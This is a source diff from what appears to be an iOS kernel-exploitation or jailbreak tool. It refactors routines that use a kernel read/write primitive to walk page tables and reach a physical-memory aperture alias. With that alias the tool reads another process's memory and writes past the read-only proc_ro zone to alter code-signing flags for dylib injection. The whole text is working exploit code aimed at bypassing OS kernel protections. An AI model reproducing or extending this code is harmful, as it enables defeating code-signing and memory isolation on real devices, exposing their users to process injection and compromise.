@@ -9941,97 +9941,163 @@ static BOOL RCDuoRemoteSpill(
     return YES;
 }
 
+static BOOL RCDuoGetSelfPmapAndAperture(
+    uint64_t *selfPmapOut, uint64_t *selfDeltaOut,
+    krw_log_block_t logger, NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    gRCProcFindLogger = logger;
+    uint64_t selfProc = 0;
+    if (!RCResolveProcByPID(getpid(), krw_info().kernelSlide,
+                            &selfProc, error)) return NO;
+    uint64_t rawRo = 0, selfRo = 0, rawTask = 0, selfTask = 0;
+    uint64_t rawMap = 0, selfMap = 0, rawPmap = 0, selfPmap = 0;
+    uint64_t selfTTE = 0, selfTTEP = 0;
+    BOOL ok = RCRead64(selfProc + o->proc_ro, &rawRo, error,
+                       @"self proc_ro");
+    selfRo = RCPointerForAccess(rawRo);
+    if (ok && !RCIsKernelPointer(selfRo)) ok = NO;
+    if (ok) ok = RCRead64(selfRo + 0x8, &rawTask, error,
+                          @"self pr_task");
+    selfTask = RCPointerForAccess(rawTask);
+    if (ok && !RCIsKernelPointer(selfTask)) ok = NO;
+    if (ok) ok = RCRead64(selfTask + o->task_map, &rawMap, error,
+                          @"self task map");
+    selfMap = RCPointerForAccess(rawMap);
+    if (ok && !RCIsKernelPointer(selfMap)) ok = NO;
+    if (ok) ok = RCRead64(selfMap + o->vm_map_pmap, &rawPmap, error,
+                          @"self vm_map pmap");
+    selfPmap = RCPointerForAccess(rawPmap);
+    if (ok && !RCIsKernelPointer(selfPmap)) ok = NO;
+    if (ok) {
+        ok = RCRead64(selfPmap + o->pmap_tte, &selfTTE, error,
+                      @"self pmap tte") &&
+            RCRead64(selfPmap + o->pmap_ttep, &selfTTEP, error,
+                     @"self pmap ttep");
+    }
+    if (!ok) {
+        RCLog(logger,
+              @"RC DUO APERTURE self_pmap_fail proc=0x%016llx ro=0x%016llx task=0x%016llx map=0x%016llx pmap=0x%016llx tte=0x%016llx ttep=0x%016llx",
+              (unsigned long long)selfProc, (unsigned long long)selfRo,
+              (unsigned long long)selfTask, (unsigned long long)selfMap,
+              (unsigned long long)selfPmap, (unsigned long long)selfTTE,
+              (unsigned long long)selfTTEP);
+        return NO;
+    }
+    uint64_t delta = selfTTE - selfTTEP;
+    if (!selfTTEP || (delta >> 48) != UINT64_C(0xffff) ||
+        (delta & UINT64_C(0x3fff)) != 0) {
+        RCLog(logger,
+              @"RC DUO APERTURE self_delta_invalid tte=0x%016llx ttep=0x%016llx delta=0x%016llx",
+              (unsigned long long)selfTTE, (unsigned long long)selfTTEP,
+              (unsigned long long)delta);
+        return NO;
+    }
+    if (selfPmapOut) *selfPmapOut = selfPmap;
+    if (selfDeltaOut) *selfDeltaOut = delta;
+    RCLog(logger,
+          @"RC DUO APERTURE self pmap=0x%016llx delta=0x%016llx tte=0x%016llx ttep=0x%016llx",
+          (unsigned long long)selfPmap, (unsigned long long)delta,
+          (unsigned long long)selfTTE, (unsigned long long)selfTTEP);
+    return YES;
+}
+
+static BOOL RCDuoWalkPmapVA(
+    uint64_t pmap, uint64_t selfDelta, uint64_t va,
+    uint64_t *paOut, uint64_t *aliasOut,
+    krw_log_block_t logger, NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    const uint64_t pageMask = UINT64_C(0x3fff);
+    const uint64_t tableMask = UINT64_C(0x0000fffffffff000);
+    uint64_t rootPA = 0, tableAlias = 0, entry = 0, tableHistory = 0;
+    const char *failStep = "init";
+    BOOL ok = pmap && RCRead64(pmap + o->pmap_ttep, &rootPA, error,
+                               @"walk pmap ttep");
+    if (!ok) failStep = "read_ttep";
+    if (ok) {
+        rootPA &= tableMask;
+        tableAlias = rootPA + selfDelta;
+        if (!rootPA || (tableAlias >> 48) != UINT64_C(0xffff)) {
+            ok = NO; failStep = "root_alias_invalid";
+        }
+    }
+    if (ok) {
+        const unsigned shifts[3] = {36, 25, 14};
+        for (unsigned level = 0; level < 3 && ok; ++level) {
+            uint64_t index = (va >> shifts[level]) & 0x7ff;
+            tableHistory = tableAlias;
+            ok = RCRead64(tableAlias + index * 8, &entry, error,
+                          @"walk page-table entry");
+            if (!ok) { failStep = "read_entry"; break; }
+            if ((entry & 3) != 3) { ok = NO; failStep = "entry_invalid"; break; }
+            if (level < 2) {
+                uint64_t childPA = entry & tableMask;
+                tableAlias = childPA + selfDelta;
+                if (!childPA || (tableAlias >> 48) != UINT64_C(0xffff)) {
+                    ok = NO; failStep = "child_alias_invalid"; break;
+                }
+            } else {
+                if ((entry & UINT64_C(0x3000)) != 0) {
+                    ok = NO; failStep = "leaf_bits12_13_nonzero"; break;
+                }
+                uint64_t pagePA = entry & tableMask;
+                uint64_t physical = pagePA | (va & pageMask);
+                uint64_t alias = physical + selfDelta;
+                if (!pagePA || (alias >> 48) != UINT64_C(0xffff)) {
+                    ok = NO; failStep = "leaf_alias_invalid"; break;
+                }
+                if (paOut) *paOut = physical;
+                if (aliasOut) *aliasOut = alias;
+            }
+        }
+    }
+    if (!ok) {
+        RCLog(logger,
+              @"RC DUO WALK fail step=%s pmap=0x%016llx va=0x%016llx delta=0x%016llx rootPA=0x%016llx table=0x%016llx entry=0x%016llx",
+              failStep, (unsigned long long)pmap, (unsigned long long)va,
+              (unsigned long long)selfDelta, (unsigned long long)rootPA,
+              (unsigned long long)tableHistory, (unsigned long long)entry);
+    }
+    return ok;
+}
+
 static BOOL RCDuoReadTargetMemoryViaAperture(
     uint64_t targetProc, uint64_t va, void *out, size_t size,
     krw_log_block_t logger, NSError **error) {
     if (!targetProc || !out || !size || size > 0x100) return NO;
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    uint64_t lowGlo = UINT64_C(0xfffffff00b2e0000) +
-        krw_info().kernelSlide;
     const uint64_t pageMask = UINT64_C(0x3fff);
-    const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
-    uint64_t magic = 0, firstPhys = 0, physMapBase = 0, physMapEnd = 0;
-    uint64_t rawRo = 0, rawTask = 0, rawMap = 0, rawPmap = 0, rawRoot = 0;
-    uint64_t apertureOffset = 0, tableVA = 0, entry = 0;
-    uint64_t pageAlias = 0;
-    const char *failStep = "init";
+    uint64_t selfPmap = 0, selfDelta = 0;
+    uint64_t rawRo = 0, ro = 0, rawTask = 0, task = 0;
+    uint64_t rawMap = 0, map = 0, rawPmap = 0, targetPmap = 0;
+    uint64_t physical = 0, pageAlias = 0;
     if ((va & pageMask) + size > 0x4000) return NO;
     if (!RCReadSessionBegin(error, @"aperture target memory")) {
         RCLog(logger, @"RC DUO APERTURE fail step=session_begin va=0x%016llx",
               (unsigned long long)va);
         return NO;
     }
-    BOOL ok =
-        RCRead64(lowGlo + 0x80, &magic, NULL, @"aperture lowGlo magic") &&
-        RCRead64(lowGlo + 0xd0, &firstPhys, NULL, @"aperture first phys") &&
-        RCRead64(lowGlo + 0xe0, &physMapBase, NULL, @"aperture base") &&
-        RCRead64(lowGlo + 0xe8, &physMapEnd, NULL, @"aperture end") &&
-        RCRead64(targetProc + o->proc_ro, &rawRo, NULL,
-                 @"aperture proc_ro");
-    if (!ok) failStep = "lowGlo_or_proc_ro";
-    if (ok && (magic != UINT64_C(0xC0DEC0DE) || !firstPhys ||
-               !physMapBase || physMapEnd <= physMapBase ||
-               firstPhys >= physMapBase)) {
-        ok = NO; failStep = "lowGlo_validate";
-    }
-    uint64_t ro = RCPointerForAccess(rawRo);
-    if (ok && !RCIsKernelPointer(ro)) { ok = NO; failStep = "ro_ptr"; }
+    BOOL ok = RCDuoGetSelfPmapAndAperture(&selfPmap, &selfDelta,
+                                          logger, error);
     if (ok) {
-        ok = RCRead64(ro + 0x8, &rawTask, NULL, @"aperture pr_task");
-        if (!ok) failStep = "read_pr_task";
+        ok = RCRead64(targetProc + o->proc_ro, &rawRo, error,
+                      @"aperture target proc_ro");
     }
-    uint64_t task = RCPointerForAccess(rawTask);
-    if (ok && !RCIsKernelPointer(task)) { ok = NO; failStep = "task_ptr"; }
-    if (ok) {
-        ok = RCRead64(task + o->task_map, &rawMap, NULL,
-                      @"aperture task map");
-        if (!ok) failStep = "read_task_map";
-    }
-    uint64_t map = RCPointerForAccess(rawMap);
-    if (ok && !RCIsKernelPointer(map)) { ok = NO; failStep = "map_ptr"; }
-    if (ok) {
-        ok = RCRead64(map + o->vm_map_pmap, &rawPmap, NULL,
-                      @"aperture map pmap");
-        if (!ok) failStep = "read_vm_map_pmap";
-    }
-    uint64_t pmap = RCPointerForAccess(rawPmap);
-    if (ok && !RCIsKernelPointer(pmap)) { ok = NO; failStep = "pmap_ptr"; }
-    if (ok) {
-        ok = RCRead64(pmap + o->pmap_tte, &rawRoot, NULL,
-                      @"aperture root");
-        if (!ok) failStep = "read_pmap_root";
-    }
-    uint64_t rootTableVA = RCPointerForAccess(rawRoot);
-    if (ok && !RCIsKernelPointer(rootTableVA)) {
-        ok = NO; failStep = "root_ptr";
-    }
-    if (ok) {
-        apertureOffset = physMapBase - firstPhys;
-        const unsigned shifts[3] = {36, 25, 14};
-        tableVA = rootTableVA;
-        for (unsigned level = 0; level < 3 && ok; ++level) {
-            uint64_t index = (va >> shifts[level]) & 0x7ff;
-            ok = RCRead64(tableVA + index * 8, &entry, NULL,
-                          @"aperture page-table entry");
-            if (!ok) { failStep = "read_pte"; break; }
-            if ((entry & 3) != 3) { ok = NO; failStep = "pte_invalid"; break; }
-            if (level < 2) {
-                uint64_t childPA = entry & tableMask;
-                tableVA = childPA + apertureOffset;
-                if (!childPA || tableVA < physMapBase ||
-                    tableVA >= physMapEnd) {
-                    ok = NO; failStep = "child_out_of_aperture"; break;
-                }
-            } else {
-                uint64_t pagePA = entry & tableMask;
-                pageAlias = pagePA + apertureOffset + (va & pageMask);
-                if (!pagePA || pageAlias < physMapBase ||
-                    pageAlias >= physMapEnd) {
-                    ok = NO; failStep = "alias_out_of_aperture"; break;
-                }
-            }
-        }
-    }
+    ro = RCPointerForAccess(rawRo);
+    if (ok && !RCIsKernelPointer(ro)) ok = NO;
+    if (ok) ok = RCRead64(ro + 0x8, &rawTask, error,
+                          @"aperture target pr_task");
+    task = RCPointerForAccess(rawTask);
+    if (ok && !RCIsKernelPointer(task)) ok = NO;
+    if (ok) ok = RCRead64(task + o->task_map, &rawMap, error,
+                          @"aperture target task map");
+    map = RCPointerForAccess(rawMap);
+    if (ok && !RCIsKernelPointer(map)) ok = NO;
+    if (ok) ok = RCRead64(map + o->vm_map_pmap, &rawPmap, error,
+                          @"aperture target vm_map pmap");
+    targetPmap = RCPointerForAccess(rawPmap);
+    if (ok && !RCIsKernelPointer(targetPmap)) ok = NO;
+    if (ok) ok = RCDuoWalkPmapVA(targetPmap, selfDelta, va,
+                                 &physical, &pageAlias, logger, error);
     if (ok) {
         uint8_t *dst = out;
         size_t done = 0;
@@ -10039,30 +10105,26 @@ static BOOL RCDuoReadTargetMemoryViaAperture(
             uint64_t qword = 0;
             size_t chunk = size - done;
             if (chunk > 8) chunk = 8;
-            ok = RCRead64(pageAlias + done, &qword, NULL,
+            ok = RCRead64(pageAlias + done, &qword, error,
                           @"aperture alias read");
             if (ok) memcpy(dst + done, &qword, chunk);
-            else failStep = "alias_read";
             done += chunk;
         }
     }
     NSError *endError = nil;
     BOOL ended = RCReadSessionEnd(&endError, @"aperture target memory");
-    if (!ok) {
+    if (ok) {
         RCLog(logger,
-              @"RC DUO APERTURE fail step=%s va=0x%016llx proc=0x%016llx ro=0x%016llx task=0x%016llx map=0x%016llx pmap=0x%016llx root=0x%016llx magic=0x%llx first=0x%llx base=0x%llx end=0x%llx entry=0x%llx table=0x%016llx",
-              failStep, (unsigned long long)va,
-              (unsigned long long)targetProc, (unsigned long long)ro,
-              (unsigned long long)task, (unsigned long long)map,
-              (unsigned long long)pmap, (unsigned long long)rootTableVA,
-              (unsigned long long)magic, (unsigned long long)firstPhys,
-              (unsigned long long)physMapBase,
-              (unsigned long long)physMapEnd,
-              (unsigned long long)entry, (unsigned long long)tableVA);
+              @"RC DUO APERTURE PASS va=0x%016llx pa=0x%016llx alias=0x%016llx size=%zu target_pmap=0x%016llx",
+              (unsigned long long)va, (unsigned long long)physical,
+              (unsigned long long)pageAlias, size,
+              (unsigned long long)targetPmap);
     } else {
         RCLog(logger,
-              @"RC DUO APERTURE PASS va=0x%016llx alias=0x%016llx size=%zu",
-              (unsigned long long)va, (unsigned long long)pageAlias, size);
+              @"RC DUO APERTURE FAIL va=0x%016llx proc=0x%016llx ro=0x%016llx task=0x%016llx map=0x%016llx pmap=0x%016llx",
+              (unsigned long long)va, (unsigned long long)targetProc,
+              (unsigned long long)ro, (unsigned long long)task,
+              (unsigned long long)map, (unsigned long long)targetPmap);
     }
     if (error && !endError && !ok && *error == nil) {
         *error = RCError(240, @"target memory aperture read failed");
@@ -10512,102 +10574,17 @@ static BOOL RCDuoInjectDylibBody(
                           &operationError, @"inject csflags qword");
     }
     /* proc_ro is allocated from the ZC_READONLY proc_ro zone.  A direct
-     * kernel store to it faults/panics.  Resolve its physical page through
-     * the task's page tables and use the SPTM physical aperture alias, which
-     * is the writable path the kernel itself uses (pmap_ro_zone_memcpy). */
+     * kernel store faults/panics.  Walk the current pmap's kernel mapping of
+     * ro+0x20 and use the current process's physical aperture alias (derived
+     * from its own pmap tte - ttep, which is per-pmap under SPTM). */
     if (readOK) {
-        KRWInfo info = krw_info();
-        uint64_t lowGlo = UINT64_C(0xfffffff00b2e0000) + info.kernelSlide;
-        uint64_t magic = 0, rawTask = 0, rawMap = 0, rawPmap = 0;
-        uint64_t rawRoot = 0, rawRootPA = 0;
-        const uint64_t pageMask = UINT64_C(0x3fff);
-        const uint64_t tableMask = UINT64_C(0x0000ffffffffc000);
-        readOK = RCRead64(lowGlo + 0x80, &magic, &operationError,
-                          @"inject lowGlo magic") &&
-            RCRead64(lowGlo + 0xd0, &firstPhys, &operationError,
-                     @"inject lowGlo first physical") &&
-            RCRead64(lowGlo + 0xe0, &physMapBase, &operationError,
-                     @"inject lowGlo physmap base") &&
-            RCRead64(lowGlo + 0xe8, &physMapEnd, &operationError,
-                     @"inject lowGlo physmap end") &&
-            RCRead64(ro + 0x8, &rawTask, &operationError,
-                     @"inject pr_task");
-        if (readOK &&
-            (magic != UINT64_C(0xC0DEC0DE) || !firstPhys || !physMapBase ||
-             physMapEnd <= physMapBase || firstPhys >= physMapBase)) {
-            readOK = NO;
-            operationError = RCError(221,
-                @"lowGlo physical-aperture metadata was invalid");
-        }
+        uint64_t selfPmap = 0, selfDelta = 0;
+        readOK = RCDuoGetSelfPmapAndAperture(&selfPmap, &selfDelta,
+                                             logger, &operationError);
         if (readOK) {
-            apertureOffset = physMapBase - firstPhys;
-            uint64_t task = RCPointerForAccess(rawTask);
-            readOK = RCIsKernelPointer(task) &&
-                RCRead64(task + o->task_map, &rawMap, &operationError,
-                         @"inject task map");
-        }
-        if (readOK) {
-            uint64_t map = RCPointerForAccess(rawMap);
-            readOK = RCIsKernelPointer(map) &&
-                RCRead64(map + o->vm_map_pmap, &rawPmap, &operationError,
-                         @"inject vm_map pmap");
-        }
-        if (readOK) {
-            uint64_t pmap = RCPointerForAccess(rawPmap);
-            readOK = RCIsKernelPointer(pmap) &&
-                RCRead64(pmap + o->pmap_tte, &rawRoot, &operationError,
-                         @"inject pmap root") &&
-                RCRead64(pmap + o->pmap_ttep, &rawRootPA, &operationError,
-                         @"inject pmap root physical");
-            if (readOK) {
-                rootTableVA = RCPointerForAccess(rawRoot);
-                if (!RCIsKernelPointer(rootTableVA) ||
-                    (rootTableVA & pageMask) != (rawRootPA & pageMask)) {
-                    readOK = NO;
-                    operationError = RCError(221,
-                        @"pmap root physical-aperture offset mismatch");
-                }
-            }
-        }
-        if (readOK) {
-            const unsigned shifts[3] = {36, 25, 14};
-            uint64_t va = ro + 0x20;
-            walkTableVA = rootTableVA;
-            for (unsigned level = 0; level < 3 && readOK; ++level) {
-                uint64_t index = (va >> shifts[level]) & 0x7ff;
-                readOK = RCRead64(walkTableVA + index * 8, &leafEntry,
-                                  &operationError,
-                                  @"inject page-table entry");
-                if (!readOK) break;
-                if ((leafEntry & 3) != 3) {
-                    readOK = NO;
-                    operationError = RCError(221,
-                        @"proc_ro page-table entry was not a leaf/table");
-                    break;
-                }
-                if (level < 2) {
-                    uint64_t childPA = leafEntry & tableMask;
-                    walkTableVA = childPA + apertureOffset;
-                    if (!childPA || walkTableVA < physMapBase ||
-                        walkTableVA >= physMapEnd) {
-                        readOK = NO;
-                        operationError = RCError(221,
-                            @"proc_ro child page table was outside physmap");
-                        break;
-                    }
-                } else {
-                    uint64_t pagePA = leafEntry & tableMask;
-                    csflagsPA = pagePA | (va & pageMask);
-                    csflagsAlias = csflagsPA + apertureOffset;
-                    if (!pagePA || csflagsAlias < physMapBase ||
-                        csflagsAlias >= physMapEnd) {
-                        readOK = NO;
-                        operationError = RCError(221,
-                            @"proc_ro physical alias was outside physmap");
-                        break;
-                    }
-                }
-            }
+            readOK = RCDuoWalkPmapVA(selfPmap, selfDelta, ro + 0x20,
+                                     &csflagsPA, &csflagsAlias,
+                                     logger, &operationError);
         }
         if (readOK) {
             uint64_t aliasQword = 0;
@@ -10620,9 +10597,8 @@ static BOOL RCDuoInjectDylibBody(
             }
             if (readOK) {
                 RCLog(logger,
-                      @"RC DUO INJECT csflags_alias ro=0x%016llx pa=0x%016llx alias=0x%016llx aperture=0x%016llx range=0x%016llx-0x%016llx",
-                      ro, csflagsPA, csflagsAlias, apertureOffset,
-                      physMapBase, physMapEnd);
+                      @"RC DUO INJECT csflags_alias ro=0x%016llx pa=0x%016llx alias=0x%016llx aperture=0x%016llx",
+                      ro, csflagsPA, csflagsAlias, selfDelta);
             }
         }
     }
